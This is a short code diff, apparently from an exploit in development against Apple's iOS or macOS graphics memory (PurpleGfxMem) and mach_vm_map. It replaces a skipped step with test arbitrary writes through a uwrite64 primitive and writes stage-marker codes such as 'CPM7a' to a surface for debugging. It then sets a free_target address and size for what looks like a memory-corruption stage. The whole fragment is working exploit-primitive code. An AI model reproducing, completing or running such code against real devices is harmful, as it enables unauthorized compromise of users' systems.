@@ -992,10 +992,12 @@
     LOG("[+] pc_address: " + pc_address.hex());
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
     uwrite64(_marker_surface + 0x3F20n, pc_address);
-    // Skip memset_pattern8 — PurpleGfxMem pages not writable in MPD
-    // pc_address contains PurpleGfxMem initial content (zeros/garbage)
-    // VFS race detection: check pread data directly for PCB instead of comparing with random_marker
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3038000000n); // "CPM08\0\0\0" — skip memset
+    // Test: try uwrite64 on mach_vm_map mapping (with mprotect RW applied)
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3037000000n); // "CPM07\0\0\0" — before uwrite test
+    uwrite64(pc_address, random_marker);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3037610000n); // "CPM7a\0\0" — uwrite succeeded!
+    uwrite64(pc_address + 0x3f00n, random_marker);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3037620000n); // "CPM7b\0\0" — uwrite at offset succeeded!
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
